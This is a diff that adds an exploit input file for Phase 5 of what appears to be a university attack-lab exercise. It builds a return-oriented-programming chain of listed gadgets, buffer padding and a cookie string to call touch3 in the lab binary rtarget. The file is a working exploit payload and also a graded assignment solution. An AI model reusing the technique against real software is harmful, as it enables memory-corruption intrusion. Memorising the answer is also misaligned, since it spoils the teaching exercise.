@@ -1,0 +1,54 @@
+/* Phase 5: ROP attack on rtarget to call touch3 with cookie string */
+/* Cookie: 0x59b997fa -> "59b997fa" */
+/* 
+Gadgets:
+1. movq %rsp, %rax           @ 0x555555555d19 (addval_190+3)
+2. movq %rax, %rdi           @ 0x555555555cb5 (addval_273+2)
+3. popq %rax; nop; ret       @ 0x555555555cdf (getval_280+2)
+4. movl %eax, %edx; nop; ret @ 0x555555555cf0 (getval_481+2)
+5. movl %edx, %ecx; cmp; ret @ 0x555555555d47 (getval_159+1)
+6. movl %ecx, %esi; nop; ret @ 0x555555555d26 (addval_436+2)
+7. lea (%rdi,%rsi,1),%rax    @ 0x555555555ce9 (add_xy)
+8. movq %rax, %rdi           @ 0x555555555cb5 (addval_273+2)
+9. touch3                    @ 0x555555555c19
+*/
+
+/* 40 bytes buffer padding */
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+
+/* Gadget 1: movq %rsp, %rax - captures %rsp pointing to next slot */
+19 5d 55 55 55 55 00 00
+
+/* Gadget 2: movq %rax, %rdi - %rdi = %rsp (pointing here) */
+b5 5c 55 55 55 55 00 00
+
+/* Gadget 3: popq %rax */
+df 5c 55 55 55 55 00 00
+
+/* Offset value: 0x48 = 72 bytes from %rsp capture point to string */
+48 00 00 00 00 00 00 00
+
+/* Gadget 4: movl %eax, %edx */
+f0 5c 55 55 55 55 00 00
+
+/* Gadget 5: movl %edx, %ecx */
+47 5d 55 55 55 55 00 00
+
+/* Gadget 6: movl %ecx, %esi */
+26 5d 55 55 55 55 00 00
+
+/* Gadget 7: add_xy -> lea (%rdi,%rsi,1), %rax */
+e9 5c 55 55 55 55 00 00
+
+/* Gadget 8: movq %rax, %rdi */
+b5 5c 55 55 55 55 00 00
+
+/* touch3 address */
+19 5c 55 55 55 55 00 00
+
+/* Cookie string "59b997fa\0" */
+35 39 62 39 39 37 66 61 00
